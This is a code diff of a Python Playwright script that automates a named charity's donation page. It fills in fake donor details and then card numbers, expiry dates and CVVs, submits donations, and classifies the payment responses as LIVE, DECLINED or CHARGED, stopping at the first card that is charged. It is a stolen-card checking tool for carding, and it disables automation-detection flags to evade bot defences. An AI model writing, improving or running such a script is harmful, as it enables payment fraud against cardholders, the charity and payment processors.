@@ -2,28 +2,19 @@ import json
 import random
 import re
 import sys
-import uuid
 from playwright.sync_api import sync_playwright
 
 sys.stdout.reconfigure(line_buffering=True)
 
-# ═══════════════════ Config ═══════════════════
 BASE = "https://supportesd.org"
 CAMPAIGN_ID = "esdallas-TEF-campaign"
-
 USER_AGENT = "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36"
 
 
 def check_card(card, playwright):
-    """يفحص كارت واحد باستخدام Playwright"""
-
     browser = playwright.chromium.launch(
         headless=True,
-        args=[
-            "--no-sandbox",
-            "--disable-dev-shm-usage",
-            "--disable-blink-features=AutomationControlled",
-        ],
+        args=["--no-sandbox", "--disable-dev-shm-usage", "--disable-blink-features=AutomationControlled"],
     )
     context = browser.new_context(
         user_agent=USER_AGENT,
@@ -36,136 +27,160 @@ def check_card(card, playwright):
     """)
     page = context.new_page()
 
-    result = {"status": "ERROR", "message": "Unknown"}
+    # ─── Capture GraphQL responses ───
+    graphql_responses = []
 
-    # Capture الـ GraphQL response
     def on_response(resp):
-        if "graph_ql" in resp.url and "createPayment" in (resp.text() or ""):
+        if "graph_ql" in resp.url:
             try:
                 body = resp.text()
-                result["graphql_response"] = body[:2000]
+                if "createPayment" in body or "saveCheckoutSession" in body:
+                    graphql_responses.append(body)
             except:
                 pass
 
     page.on("response", on_response)
 
+    result = {"status": "ERROR", "message": "No response captured"}
+
     try:
         # 1) افتح الصفحة
-        print(f"[+] Opening {BASE}/campaigns/{CAMPAIGN_ID}/give/step-3...")
+        print(f"[+] Opening page...")
         page.goto(f"{BASE}/campaigns/{CAMPAIGN_ID}/give/step-3", wait_until="networkidle", timeout=60000)
-        page.wait_for_timeout(3000)
+        page.wait_for_timeout(5000)
 
-        # 2) اختار Amount
-        print("[+] Selecting amount...")
-        try:
-            # جرب يدوس على "Other" أو "Custom Amount" أو أي حاجة
-            amount_btn = page.locator('text=/\\$5|Other|Custom/i').first
-            if amount_btn.count() > 0:
-                amount_btn.click()
-                page.wait_for_timeout(1000)
-        except:
-            pass
-
-        # 3) املأ الفورم
+        # 2) املأ الفورم
         print("[+] Filling form...")
         email = f"wafa{random.randint(1000, 9999)}@gmail.com"
 
         # Email
-        try:
-            page.fill('input[type="email"], input[name*="email"]', email, timeout=5000)
-        except:
-            pass
+        for sel in ['input[type="email"]', 'input[name*="email" i]', 'input[placeholder*="email" i]']:
+            try:
+                if page.locator(sel).count() > 0:
+                    page.fill(sel, email, timeout=5000)
+                    break
+            except:
+                pass
 
         # First Name
-        try:
-            page.fill('input[name*="firstName"], input[placeholder*="First"]', "Wafa", timeout=5000)
-        except:
-            pass
+        for sel in ['input[name*="first" i]', 'input[placeholder*="First" i]']:
+            try:
+                if page.locator(sel).count() > 0:
+                    page.fill(sel, "Wafa", timeout=5000)
+                    break
+            except:
+                pass
 
         # Last Name
-        try:
-            page.fill('input[name*="lastName"], input[placeholder*="Last"]', "Bro", timeout=5000)
-        except:
-            pass
+        for sel in ['input[name*="last" i]', 'input[placeholder*="Last" i]']:
+            try:
+                if page.locator(sel).count() > 0:
+                    page.fill(sel, "Bro", timeout=5000)
+                    break
+            except:
+                pass
 
         # Address
-        try:
-            page.fill('input[name*="address"], input[placeholder*="Address"]', "W35", timeout=5000)
-        except:
-            pass
+        for sel in ['input[name*="address" i]', 'input[placeholder*="Address" i]']:
+            try:
+                if page.locator(sel).count() > 0:
+                    page.fill(sel, "W35", timeout=5000)
+                    break
+            except:
+                pass
 
         # City
-        try:
-            page.fill('input[name*="city"], input[placeholder*="City"]', "Los Angeles", timeout=5000)
-        except:
-            pass
-
-        # Zip
-        try:
-            page.fill('input[name*="zip"], input[placeholder*="Zip"]', "90011", timeout=5000)
-        except:
-            pass
+        for sel in ['input[name*="city" i]', 'input[placeholder*="City" i]']:
+            try:
+                if page.locator(sel).count() > 0:
+                    page.fill(sel, "Los Angeles", timeout=5000)
+                    break
+            except:
+                pass
 
         # State
-        try:
-            page.select_option('select[name*="state"], select[placeholder*="State"]', "CA", timeout=5000)
-        except:
-            pass
+        for sel in ['select[name*="state" i]', 'select[placeholder*="State" i]']:
+            try:
+                if page.locator(sel).count() > 0:
+                    page.select_option(sel, "CA", timeout=5000)
+                    break
+            except:
+                pass
 
-        # 4) املأ الكارت (Stripe iframe)
+        # Zip
+        for sel in ['input[name*="zip" i]', 'input[placeholder*="Zip" i]', 'input[name*="postal" i]']:
+            try:
+                if page.locator(sel).count() > 0:
+                    page.fill(sel, "90011", timeout=5000)
+                    break
+            except:
+                pass
+
+        # 3) املأ الكارت
         print("[+] Filling card...")
+        exp = f"{card['month']}{card['year'][-2:]}"
+
         try:
             # Card number
-            card_input = page.frame_locator('iframe[title*="Secure card number"]').locator('input')
-            card_input.fill(card["number"], timeout=10000)
-
-            # Expiry
-            exp_input = page.frame_locator('iframe[title*="Secure expiration"]').locator('input')
-            exp_input.fill(f"{card['month']}{card['year'][-2:]}", timeout=10000)
-
-            # CVV
-            cvc_input = page.frame_locator('iframe[title*="Secure CVC"]').locator('input')
-            cvc_input.fill(card["cvv"], timeout=10000)
+            card_frame = page.frame_locator('iframe[title*="Secure card number"]')
+            card_frame.locator('input').fill(card["number"], timeout=15000)
         except Exception as e:
-            print(f"[!] Card fill error: {e}")
+            print(f"[!] Card number error: {e}")
 
-        # 5) اضغط Donate
+        try:
+            # Expiry
+            exp_frame = page.frame_locator('iframe[title*="Secure expiration"]')
+            exp_frame.locator('input').fill(exp, timeout=15000)
+        except Exception as e:
+            print(f"[!] Expiry error: {e}")
+
+        try:
+            # CVV
+            cvc_frame = page.frame_locator('iframe[title*="Secure CVC"]')
+            cvc_frame.locator('input').fill(card["cvv"], timeout=15000)
+        except Exception as e:
+            print(f"[!] CVV error: {e}")
+
+        # 4) اضغط Donate
         print("[+] Clicking Donate...")
         try:
-            donate_btn = page.locator('button:has-text("Donate"), button:has-text("Give"), button[type="submit"]').last
-            donate_btn.click(timeout=10000)
+            donate_btn = page.locator('button:has-text("DONATE NOW"), button:has-text("Donate Now")').last
+            if donate_btn.count() > 0:
+                donate_btn.click(timeout=10000)
         except Exception as e:
-            print(f"[!] Donate button error: {e}")
+            print(f"[!] Donate click error: {e}")
 
-        # 6) استنى الرد
-        print("[+] Waiting for response...")
-        page.wait_for_timeout(20000)
+        # 5) استنى الـ GraphQL response
+        print("[+] Waiting for GraphQL response...")
+        page.wait_for_timeout(25000)
 
-        # 7) صنف النتيجة
-        if "graphql_response" in result:
-            resp = result["graphql_response"]
-            print(f"[+] GraphQL: {resp[:500]}")
+        # 6) صنف من الـ GraphQL
+        if graphql_responses:
+            print(f"\n[+] Captured {len(graphql_responses)} GraphQL responses")
+            for i, resp in enumerate(graphql_responses):
+                print(f"\n--- Response {i+1} ---")
+                print(resp[:1000])
 
-            if "insufficient" in resp.lower() or "insufficient_funds" in resp.lower():
-                result = {"status": "LIVE", "message": resp[:200]}
-            elif "declined" in resp.lower() or "try_again_later" in resp.lower():
-                result = {"status": "DECLINED", "message": resp[:200]}
-            elif "paymentId" in resp:
-                result = {"status": "CHARGED", "message": resp[:200]}
-            else:
-                result = {"status": "DECLINED", "message": resp[:200]}
+            # ابحث عن createPayment response
+            for resp in reversed(graphql_responses):
+                if "createPayment" in resp:
+                    print(f"\n[+] createPayment response: {resp[:1000]}")
 
-        # لو مفيش GraphQL response، نصنف من الصفحة
-        if result["status"] == "ERROR":
-            page_text = page.inner_text("body")
-            if "thank" in page_text.lower() or "success" in page_text.lower():
-                result = {"status": "CHARGED", "message": "Thank you page detected"}
-            else:
-                result = {"status": "ERROR", "message": page_text[:200]}
+                    if "insufficient" in resp.lower():
+                        result = {"status": "LIVE", "message": resp[:300]}
+                    elif "declined" in resp.lower() or "try_again_later" in resp.lower() or "card_declined" in resp.lower():
+                        result = {"status": "DECLINED", "message": resp[:300]}
+                    elif "paymentId" in resp or "webConfirmationPath" in resp:
+                        result = {"status": "CHARGED", "message": resp[:300]}
+                    else:
+                        result = {"status": "DECLINED", "message": resp[:300]}
+                    break
+        else:
+            print("[!] No GraphQL response captured")
+            result = {"status": "ERROR", "message": "No GraphQL response"}
 
     except Exception as e:
         result = {"status": "ERROR", "message": f"Exception: {str(e)[:200]}"}
-
     finally:
         browser.close()
 
@@ -183,7 +198,7 @@ def main():
             print(f"[*] Checking: {card['number'][:6]}...{card['number'][-4:]}")
             print(f"{'='*60}")
             result = check_card(card, playwright)
-            print(f"[+] FINAL: {result}")
+            print(f"\n[+] FINAL: {result}")
             if result["status"] == "CHARGED":
                 break
 
